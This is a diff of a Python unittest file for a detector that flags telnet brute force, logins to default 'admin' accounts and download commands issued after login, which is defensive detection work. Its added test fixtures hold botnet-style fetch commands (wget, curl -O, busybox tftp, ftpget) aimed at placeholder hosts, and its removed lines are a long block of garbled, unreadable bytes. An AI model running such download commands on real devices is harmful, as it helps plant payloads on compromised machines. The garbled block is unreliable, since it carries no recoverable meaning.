@@ -28,8 +28,178 @@ def event(timestamp, source_ip, event_name, username="", service="telnet-simulat
 class DetectorV2Tests(unittest.TestCase):
     def test_positive_sample_triggers_all_three_rules(self):
         alerts, invalid_lines = detector.run_detector(SAMPLES / "positive_auth.log")
-        self.assertEqual[˜[YÛ[™\Ë
-BˆÙ[‹˜\ÜÙ\\]X[
-ˆØ[\Èœ[WÛ˜[YH—H›Üˆ[\[ˆ[\ßKˆÈ•S‘UÐ”•UWÑ“ÔÑH‹‘QUSÐPÐÓÕS•ÔÕPÐÑTÔÈ‹”ÔÕÓÑÒS—ÑÕÓ“ÐQÐÓÓSPS‘ŸKˆ
-BˆÙ[‹˜\ÜÙ\\]X[
-[Š[\ÊKÊB‚ˆYˆ\ÝÛ™YØ]]™WÜØ[\WÝšYÙÙ\œ×Û›×Ü[\ÊÙ[ŠN‚ˆ[\Ë[˜[YÛ[™\ÈH]XÝÜ‹œ[—Ù]XÝÜŠÐSTTÈÈ›™YØ]]™WØ]]›ÙÈŠBˆÙ[‹˜\ÜÙ\\]X[–çfÆ–EöÆ–æW2Â¢6VÆbæ76W'DWVÂ†ÆW'G2ÂµÒ ¢FVbFW7Eöf7Eö''WFUöf÷&6U÷&WV—&W5÷F‡&W6†öÆEög&öÕ÷6ÖU÷6÷W&6UöæE÷6W'f–6R‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…öf–ÆVB"’À¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã""Â&WF…öf–ÆVB"’À¢WfVçB‚###bÓ"Ó#5C££%¢"Â#ããã"Â&WF…öf–ÆVB"Â6W'f–6SÒ'76‚"’À¢Ð¢6VÆbæ76W'DWVÂ†FWFV7F÷"æFWFV7E÷FVÆæWEö''WFUöf÷&6R‡&V6÷&G2’ÂµÒ ¢FVbFW7Eöf7Eö''WFUöf÷&6U÷F‡&W6†öÆEö—5ö–æ6ÇW6—fUöEóc÷6V6öæG2‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…öf–ÆVB"’À¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…öf–ÆVB"’À¢Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7E÷FVÆæWEö''WFUöf÷&6R‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â¢6VÆbæ76W'DWVÂ†ÆW'G5³Õ²&GF6µ÷FV6†æ—VUö–B%ÒÂ%Cã"¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G5³Õ²&Wf–FVæ6R%Ò’Â" ¢FVbFW7Eöf7Eö''WFUöf÷&6UöVÖ—G5ööæÇ•ööæUöÆW'E÷W%ö7F—fUö'W'7B‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…öf–ÆVB"’À¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…öf–ÆVB"’À¢WfVçB‚###bÓ"Ó#5C££%¢"Â#ããã"Â&WF…öf–ÆVB"’À¢Ð¢6VÆbæ76W'DWVÂ†ÆVâ†FWFV7F÷"æFWFV7E÷FVÆæWEö''WFUöf÷&6R‡&V6÷&G2’’Â ¢FVbFW7E÷6Æ÷uöf–ÇW&W5ö7&÷75÷6÷W&6Uö—5÷G&–vvW%÷v–FU÷'VÆR‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB†b###bÓ"Ó#5C§¶Ö–çWFS£&GÓ£¢"Âb#ããç¶—Ò"Â&WF…öf–ÆVB"¢f÷"’ÂÖ–çWFR–âVçVÖW&FR‚ƒÂ"ÂBÂbÂ‚’Â7F'CÓ¢Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7E÷FVÆæWEö''WFUöf÷&6R‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â¢6VÆbæ76W'DWVÂ†ÆW'G5³Õ²''VÆUöæÖR%ÒÂ%DTÄäUEô%%UDUôdõ$4R"¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G5³Õ²&Wf–FVæ6R%Ò’ÂR¢6VÆbæ76W'DWVÂ†ÆVâ‡¶—FVÕ²'6÷W&6Uö—%Òf÷"—FVÒ–âÆW'G5³Õ²&Wf–FVæ6R%×Ò’ÂR ¢FVbFW7Eöf÷W%öF—7G&–'WFVEöf–ÇW&W5öFõöæ÷E÷&V6…÷v–FU÷F‡&W6†öÆB‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB†b###bÓ"Ó#5C§¶Ö–çWFS£&GÓ£¢"Âb#ããç¶—Ò"Â&WF…öf–ÆVB"¢f÷"’ÂÖ–çWFR–âVçVÖW&FR‚ƒÂ"ÂBÂb’Â7F'CÓ¢Ð¢6VÆbæ76W'DWVÂ†FWFV7F÷"æFWFV7E÷FVÆæWEö''WFUöf÷&6R‡&V6÷&G2’ÂµÒ ¢FVbFW7Eöf—fUöf7Eöf–ÇW&W5ög&öÕööæU÷6÷W&6UöFõöæ÷EöGWÆ–6FU÷v–FUöÆW'B‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB†b###bÓ"Ó#5C££¶—Õ¢"Â#ããã"Â&WF…öf–ÆVB"¢f÷"’–â&ævRƒR¢Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7E÷FVÆæWEö''WFUöf÷&6R‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â ¢FVbFW7EöFVfVÇEö66÷VçE÷7V66W75öÆW'G5÷v—F†÷WE÷&–÷%öf–ÇW&R‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB‚###bÓ"Ó#5C££¢"Â#ããã""Â&WF…÷7V66W72"ÂW6W&æÖSÒ&FÖ–â"•Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7EöFVfVÇEö66÷VçE÷7V66W72‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â¢6VÆbæ76W'DWVÂ†ÆW'G5³Õ²&GF6µ÷FV6†æ—VUö–B%ÒÂ%Cs‚ã" ¢FVbFW7EöFVfVÇEö66÷VçE÷7V66W75ö—5öæ÷EöÆ–Ö—FVE÷Fõ÷6ÖU÷6÷W&6Uö5öf–ÇW&R‡6VÆb“ ¢&V6÷&G2Ò°¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…öf–ÆVB"ÂW6W&æÖSÒ&FÖ–â"’À¢WfVçB‚###bÓ"Ó#5C££¢"Â#ããã""Â&WF…÷7V66W72"ÂW6W&æÖSÒ&FÖ–â"’À¢Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7EöFVfVÇEö66÷VçE÷7V66W72‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â¢6VÆbæ76W'DWVÂ†ÆW'G5³Õ²'6÷W&6R%ÒÂ#ããã"" ¢FVbFW7EöFVfVÇEö66÷VçE÷'VÆUö—5ö66Uö–ç6Vç6—F—fR‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…÷7V66W72"ÂW6W&æÖSÒ$DÔ”â"•Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7EöFVfVÇEö66÷VçE÷7V66W72‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â ¢FVbFW7EöæöåöFVfVÇEö66÷VçE÷7V66W75öFöW5öæ÷EöÆW'B‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&WF…÷7V66W72"ÂW6W&æÖSÒ&÷W&F÷""•Ð¢6VÆbæ76W'DWVÂ†FWFV7F÷"æFWFV7EöFVfVÇEö66÷VçE÷7V66W72‡&V6÷&G2’ÂµÒ ¢FVbFW7EöF÷væÆöE÷'VÆU÷&W6W'fW5÷6–×VÆF–öåöfÆw2‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB€¢###bÓ"Ó#5C££¢"Â#ããã"Â'6–×VÆFVEöF÷væÆöEö6öÖÖæB"À¢W6W&æÖSÒ&FÖ–â"Â6öÖÖæCÒ'vvWB‡GG¢òöf—&×v&Ræ–çfÆ–BöFVÖòæ&–â"À¢W†V7WFVCÔfÇ6RÂæWGv÷&µ÷&WVW7EöÖFSÔfÇ6RÀ¢•Ð¢ÆW'G2ÒFWFV7F÷"æFWFV7EöF÷væÆöEö6öÖÖæB‡&V6÷&G2¢6VÆbæ76W'DWVÂ†ÆVâ†ÆW'G2’Â¢6VÆbæ76W'DfÇ6R†ÆW'G5³Õ²&Wf–FVæ6R%Õ³Õ²&W†V7WFVB%Ò¢6VÆbæ76W'DfÇ6R†ÆW'G5³Õ²&Wf–FVæ6R%Õ³Õ²&æWGv÷&µ÷&WVW7EöÖFR%Ò ¢FVbFW7EöF÷væÆöE÷'VÆUöFWFV7G5ö'6öÇWFU÷F…ö7W&Åö6öÖÖæB‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB€¢###bÓ"Ó#5C££¢"Â#ããã"Â'÷7EöÆöv–åö6öÖÖæB"À¢6öÖÖæCÒ"÷W7"ö&–âö7W&ÂÔò‡GG¢òöW†×ÆRæ–çfÆ–Böf–ÆR"ÂW†V7WFVCÔfÇ6RÀ¢•Ð¢6VÆbæ76W'DWVÂ†ÆVâ†FWFV7F÷"æFWFV7EöF÷væÆöEö6öÖÖæB‡&V6÷&G2’’Â ¢FVbFW7EöF÷væÆöE÷'VÆUöFWFV7G5ö'W7–&÷…÷FgGö6öÖÖæB‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB€¢###bÓ"Ó#5C££¢"Â#ããã"Â'÷7EöÆöv–åö6öÖÖæB"À¢6öÖÖæCÒ"ö&–âö'W7–&÷‚FgGÖr×"FVÖòæ&–â“"ãã"ã"ÂW†V7WFVCÔfÇ6RÀ¢•Ð¢6VÆbæ76W'DWVÂ†ÆVâ†FWFV7F÷"æFWFV7EöF÷væÆöEö6öÖÖæB‡&V6÷&G2’’Â ¢FVbFW7EöF÷væÆöE÷'VÆUöFWFV7G5ögGvWEö6öÖÖæB‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB€¢###bÓ"Ó#5C££¢"Â#ããã"Â'÷7EöÆöv–åö6öÖÖæB"À¢6öÖÖæCÒ&gGvWB“"ãã"ãFVÖòæ&–â"ÂW†V7WFVCÔfÇ6RÀ¢•Ð¢6VÆbæ76W'DWVÂ†ÆVâ†FWFV7F÷"æFWFV7EöF÷væÆöEö6öÖÖæB‡&V6÷&G2’’Â ¢FVbFW7EöF÷væÆöEöWfVçEöÆ–5ö—5öFWFV7FVE÷v—F†÷WEö6öÖÖæEöf–VÆB‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB‚###bÓ"Ó#5C££¢"Â#ããã"Â&f–ÆU÷G&ç6fW""•Ð¢6VÆbæ76W'DWVÂ†ÆVâ†FWFV7F÷"æFWFV7EöF÷væÆöEö6öÖÖæB‡&V6÷&G2’’Â ¢FVbFW7EöF÷væÆöE÷&Vf—…öFWFV7F–öåö—5ö66Uö–ç6Vç6—F—fR‡6VÆb“ ¢&V6÷&G2Ò¶WfVçB€¢###bÓ"Ó#5C££¢"Â#ããã"Â'÷7EöÆöv–åö6öÖÖæB"À¢6öÖÖæCÒ"'W7”&÷…ÇEvvWB‡GG¢òöW†×ÆRæ–çfÆ–Böf–ÆR"ÂW†V7WFVCÔfÇ6RÀ¢•Ð¢6VÆbæ76W'DWVÂ†ÆVâ†FWFV7F÷"æFWFV7EöF÷væÆöEö6öÖÖæB‡&V6÷&G2’’Â ¢FVbFW7EöÖÆf÷&ÖVEöæEö–æ6ö×ÆWFUöÆ–æW5ö&U÷6¶—VB‡6VÆb“ ¢fÆ–BÒ§6öâæGV×2‡°¢'F–ÖW7F×#¢###bÓ"Ó#5C££¢"Â'6÷W&6Uö—#¢#ããã"À¢'6W'f–6R#¢'FVÆæWB×6–×VÆF÷""Â&WfVçB#¢&WF…öf–ÆVB"À¢Ò¢v—F‚FV×f–ÆRåFV×÷&'”F—&V7F÷'’‚’2F—&V7F÷'“ ¢–çWEöf–ÆRÒF‚†F—&V7F÷'’’ò&Ö—†VBæÆör ¢–çWEöf–ÆRçw&—FU÷FW‡B‡fÆ–B²%Æææ÷BÖ§6öåÆçµÂ&WfVçEÂ#¥Â&WF…öf–ÆVEÂ'ÕÆâ"ÂVæ6öF–æsÒ'WFbÓ‚"¢WfVçG2Â–çfÆ–EöÆ–æW2ÒFWFV7F÷"æÆöEöWfVçG2†–çWEöf–ÆR¢6VÆbæ76W'DWVÂ†ÆVâ†WfVçG2’Â¢6VÆbæ76W'DWVÁ¥¹Ù…±¥‘}±¥¹•Ì°€È¤((€€€‘•˜Ñ•ÍÑ}…±•ÉÑ}¡…Í}É•ÅÕ¥É•‘}©Í½¹}™¥•±‘Ì¡Í•±˜¤è(€€€€€€€É•½É‘Ì€ôl(€€€€€€€€€€€•Ù•¹Ð ˆÈÀÈØ´ÄÈ´ÈÍPÄÀèÀÀèÀÁhˆ°€ˆÄÀ¸À¸À¸Äˆ°€‰…ÕÑ¡}™…¥±•ˆ¤°(€€€€€€€€€€€•Ù•¹Ð ˆÈÀÈØ´ÄÈ´ÈÍPÄÀèÀÀèÀÅhˆ°€ˆÄÀ¸À¸À¸Äˆ°€‰…ÕÑ¡}™…¥±•ˆ¤°(€€€€€€€t(€€€€€€€…±•ÉÐ€ô‘•Ñ•Ñ½È¹…¹…±åé•}•Ù•¹ÑÌ¡É•½É‘Ì¥lÁt(€€€€€€€Í•±˜¹…ÍÍ•ÉÑÅÕ…°¡Í•Ð¡…±•ÉÐ¤°ì(€€€€€€€€€€€€‰Ñ¥µ•ÍÑ…µÀˆ°€‰Í½ÕÉ”ˆ°€‰ÉÕ±•}¹…µ”ˆ°€‰…ÑÑ…­}Ñ•¡¹¥ÅÕ•}¥ˆ°€‰Í•Ù•É¥Ñäˆ°€‰•Ù¥‘•¹”ˆ(€€€€€€€ô¤((€€€‘•˜Ñ•ÍÑ}±¥}ÁÉ¥¹ÑÍ}½¹•}©Í½¹}½‰©•Ñ}Á•É}…±•ÉÐ¡Í•±˜¤è(€€€€€€€½ÕÑÁÕÐ°•ÉÉ½ÉÌ€ô¥¼¹MÑÉ¥¹%< ¤°¥¼¹MÑÉ¥¹%< ¤(€€€€€€€Ý¥Ñ ½¹Ñ•áÑ±¥ˆ¹É•‘¥É•Ñ}ÍÑ‘½ÕÐ¡½ÕÑÁÕÐ¤°½¹Ñ•áÑ±¥ˆ¹É•‘¥É•Ñ}ÍÑ‘•ÉÈ¡•ÉÉ½ÉÌ¤è(€€€€€€€€€€€•á¥Ñ}½‘”€ô‘•Ñ•Ñ½È¹µ…¥¸¡lˆ´µ¥¹ÁÕÐˆ°ÍÑÈ¡M5A1L€¼€‰Á½Í¥Ñ¥Ù•}…ÕÑ ¹±½œˆ¥t¤(€€€€€€€±¥¹•Ì€ô½ÕÑÁÕÐ¹•ÑÙ…±Õ” ¤¹ÍÑÉ¥À ¤¹ÍÁ±¥Ñ±¥¹•Ì ¤(€€€€€€€Í•±˜¹…ÍÍ•ÉÑÅÕ…°¡•á¥Ñ}½‘”°€À¤(€€€€€€€Í•±˜¹…ÍÍ•ÉÑÅÕ…°¡±•¸¡±¥¹•Ì¤°€Ì¤(€€€€€€€™½È±¥¹”¥¸±¥¹•Ìè(€€€€€€€€€€€Í•±˜¹…ÍÍ•ÉÑ%Í%¹ÍÑ…¹”¡©Í½¸¹±½…‘Ì¡±¥¹”¤°‘¥Ð¤(€€€€€€€Í•±˜¹…ÍÍ•ÉÑÅÕ…°¡•ÉÉ½ÉÌ¹•ÑÙ…±Õ” ¤°€ˆˆ¤((€€€‘•˜Ñ•ÍÑ}±¥}µ¥ÍÍ¥¹}™¥±•}É•ÑÕÉ¹Í}•ÉÉ½É}½‘”¡Í•±˜¤è(€€€€€€€•ÉÉ½ÉÌ€ô¥¼¹MÑÉ¥¹%< ¤(€€€€€€€Ý¥Ñ ½¹Ñ•áÑ±¥ˆ¹É•‘¥É•Ñ}ÍÑ‘•ÉÈ¡•ÉÉ½ÉÌ¤è(€€€€€€€€€€€•á¥Ñ}½‘”€ô‘•Ñ•Ñ½È¹µ…¥¸¡lˆ´µ¥¹ÁÕÐˆ°€‰Ñ¡¥Ìµ™¥±”µ‘½•Ìµ¹½Ðµ•á¥ÍÐ¹±½œ‰t¤(€€€€€€€Í•±˜¹…ÍÍ•ÉÑÅÕ…°¡•á¥Ñ}½‘”°€Ä¤(€€€€€€€Í•±˜¹…ÍÍ•ÉÑ%¸ ‰%¹ÁÕÐ•ÉÉ½Èèˆ°•ÉÉ½ÉÌ¹•ÑÙ…±Õ” ¤¤(()¥˜}}¹…µ•}|€ôô€‰}}µ…¥¹}|ˆè(€€€Õ¹¥ÑÑ•ÍÐ¹µ…¥¸ ¤(
+        self.assertEqual(invalid_lines, 0)
+        self.assertEqual(
+            {alert["rule_name"] for alert in alerts},
+            {"TELNET_BRUTE_FORCE", "DEFAULT_ACCOUNT_SUCCESS", "POST_LOGIN_DOWNLOAD_COMMAND"},
+        )
+        self.assertEqual(len(alerts), 3)
+
+    def test_negative_sample_triggers_no_rules(self):
+        alerts, invalid_lines = detector.run_detector(SAMPLES / "negative_auth.log")
+        self.assertEqual(invalid_lines, 0)
+        self.assertEqual(alerts, [])
+
+    def test_fast_brute_force_requires_threshold_from_same_source_and_service(self):
+        records = [
+            event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_failed"),
+            event("2026-12-23T10:00:01Z", "10.0.0.2", "auth_failed"),
+            event("2026-12-23T10:00:02Z", "10.0.0.1", "auth_failed", service="ssh"),
+        ]
+        self.assertEqual(detector.detect_telnet_brute_force(records), [])
+
+    def test_fast_brute_force_threshold_is_inclusive_at_60_seconds(self):
+        records = [
+            event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_failed"),
+            event("2026-12-23T10:01:00Z", "10.0.0.1", "auth_failed"),
+        ]
+        alerts = detector.detect_telnet_brute_force(records)
+        self.assertEqual(len(alerts), 1)
+        self.assertEqual(alerts[0]["attack_technique_id"], "T1110.001")
+        self.assertEqual(len(alerts[0]["evidence"]), 2)
+
+    def test_fast_brute_force_emits_only_one_alert_per_active_burst(self):
+        records = [
+            event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_failed"),
+            event("2026-12-23T10:00:01Z", "10.0.0.1", "auth_failed"),
+            event("2026-12-23T10:00:02Z", "10.0.0.1", "auth_failed"),
+        ]
+        self.assertEqual(len(detector.detect_telnet_brute_force(records)), 1)
+
+    def test_slow_failures_across_source_ips_trigger_wide_rule(self):
+        records = [
+            event(f"2026-12-23T10:{minute:02d}:00Z", f"10.0.0.{i}", "auth_failed")
+            for i, minute in enumerate((0, 2, 4, 6, 8), start=1)
+        ]
+        alerts = detector.detect_telnet_brute_force(records)
+        self.assertEqual(len(alerts), 1)
+        self.assertEqual(alerts[0]["rule_name"], "TELNET_BRUTE_FORCE")
+        self.assertEqual(len(alerts[0]["evidence"]), 5)
+        self.assertEqual(len({item["source_ip"] for item in alerts[0]["evidence"]}), 5)
+
+    def test_four_distributed_failures_do_not_reach_wide_threshold(self):
+        records = [
+            event(f"2026-12-23T10:{minute:02d}:00Z", f"10.0.0.{i}", "auth_failed")
+            for i, minute in enumerate((0, 2, 4, 6), start=1)
+        ]
+        self.assertEqual(detector.detect_telnet_brute_force(records), [])
+
+    def test_five_fast_failures_from_one_source_do_not_duplicate_wide_alert(self):
+        records = [
+            event(f"2026-12-23T10:00:0{i}Z", "10.0.0.1", "auth_failed")
+            for i in range(5)
+        ]
+        alerts = detector.detect_telnet_brute_force(records)
+        self.assertEqual(len(alerts), 1)
+
+    def test_default_account_success_alerts_without_prior_failure(self):
+        records = [event("2026-12-23T10:00:01Z", "10.0.0.2", "auth_success", username="admin")]
+        alerts = detector.detect_default_account_success(records)
+        self.assertEqual(len(alerts), 1)
+        self.assertEqual(alerts[0]["attack_technique_id"], "T1078.001")
+
+    def test_default_account_success_is_not_limited_to_same_source_as_failure(self):
+        records = [
+            event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_failed", username="admin"),
+            event("2026-12-23T10:00:01Z", "10.0.0.2", "auth_success", username="admin"),
+        ]
+        alerts = detector.detect_default_account_success(records)
+        self.assertEqual(len(alerts), 1)
+        self.assertEqual(alerts[0]["source"], "10.0.0.2")
+
+    def test_default_account_rule_is_case_insensitive(self):
+        records = [event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_success", username="ADMIN")]
+        alerts = detector.detect_default_account_success(records)
+        self.assertEqual(len(alerts), 1)
+
+    def test_non_default_account_success_does_not_alert(self):
+        records = [event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_success", username="operator")]
+        self.assertEqual(detector.detect_default_account_success(records), [])
+
+    def test_download_rule_preserves_simulation_flags(self):
+        records = [event(
+            "2026-12-23T10:00:00Z", "10.0.0.1", "simulated_download_command",
+            username="admin", command="wget http://firmware.invalid/demo.bin",
+            executed=False, network_request_made=False,
+        )]
+        alerts = detector.detect_download_command(records)
+        self.assertEqual(len(alerts), 1)
+        self.assertFalse(alerts[0]["evidence"][0]["executed"])
+        self.assertFalse(alerts[0]["evidence"][0]["network_request_made"])
+
+    def test_download_rule_detects_absolute_path_curl_command(self):
+        records = [event(
+            "2026-12-23T10:00:00Z", "10.0.0.1", "post_login_command",
+            command="/usr/bin/curl -O http://example.invalid/file", executed=False,
+        )]
+        self.assertEqual(len(detector.detect_download_command(records)), 1)
+
+    def test_download_rule_detects_busybox_tftp_command(self):
+        records = [event(
+            "2026-12-23T10:00:00Z", "10.0.0.1", "post_login_command",
+            command="/bin/busybox tftp -g -r demo.bin 192.0.2.10", executed=False,
+        )]
+        self.assertEqual(len(detector.detect_download_command(records)), 1)
+
+    def test_download_rule_detects_ftpget_command(self):
+        records = [event(
+            "2026-12-23T10:00:00Z", "10.0.0.1", "post_login_command",
+            command="ftpget 192.0.2.10 demo.bin", executed=False,
+        )]
+        self.assertEqual(len(detector.detect_download_command(records)), 1)
+
+    def test_download_event_alias_is_detected_without_command_field(self):
+        records = [event("2026-12-23T10:00:00Z", "10.0.0.1", "file_transfer")]
+        self.assertEqual(len(detector.detect_download_command(records)), 1)
+
+    def test_download_prefix_detection_is_case_insensitive(self):
+        records = [event(
+            "2026-12-23T10:00:00Z", "10.0.0.1", "post_login_command",
+            command="  BusyBox\tWget http://example.invalid/file", executed=False,
+        )]
+        self.assertEqual(len(detector.detect_download_command(records)), 1)
+
+    def test_malformed_and_incomplete_lines_are_skipped(self):
+        valid = json.dumps({
+            "timestamp": "2026-12-23T10:00:00Z", "source_ip": "10.0.0.1",
+            "service": "telnet-simulator", "event": "auth_failed",
+        })
+        with tempfile.TemporaryDirectory() as directory:
+            input_file = Path(directory) / "mixed.log"
+            input_file.write_text(valid + "\nnot-json\n{\"event\":\"auth_failed\"}\n", encoding="utf-8")
+            events, invalid_lines = detector.load_events(input_file)
+        self.assertEqual(len(events), 1)
+        self.assertEqual(invalid_lines, 2)
+
+    def test_alert_has_required_json_fields(self):
+        records = [
+            event("2026-12-23T10:00:00Z", "10.0.0.1", "auth_failed"),
+            event("2026-12-23T10:00:01Z", "10.0.0.1", "auth_failed"),
+        ]
+        alert = detector.analyze_events(records)[0]
+        self.assertEqual(set(alert), {
+            "timestamp", "source", "rule_name", "attack_technique_id", "severity", "evidence"
+        })
+
+    def test_cli_prints_one_json_object_per_alert(self):
+        output, errors = io.StringIO(), io.StringIO()
+        with contextlib.redirect_stdout(output), contextlib.redirect_stderr(errors):
+            exit_code = detector.main(["--input", str(SAMPLES / "positive_auth.log")])
+        lines = output.getvalue().strip().splitlines()
+        self.assertEqual(exit_code, 0)
+        self.assertEqual(len(lines), 3)
+        for line in lines:
+            self.assertIsInstance(json.loads(line), dict)
+        self.assertEqual(errors.getvalue(), "")
+
+    def test_cli_missing_file_returns_error_code(self):
+        errors = io.StringIO()
+        with contextlib.redirect_stderr(errors):
+            exit_code = detector.main(["--input", "this-file-does-not-exist.log"])
+        self.assertEqual(exit_code, 1)
+        self.assertIn("Input error:", errors.getvalue())
+
+
+if __name__ == "__main__":
+    unittest.main()
+
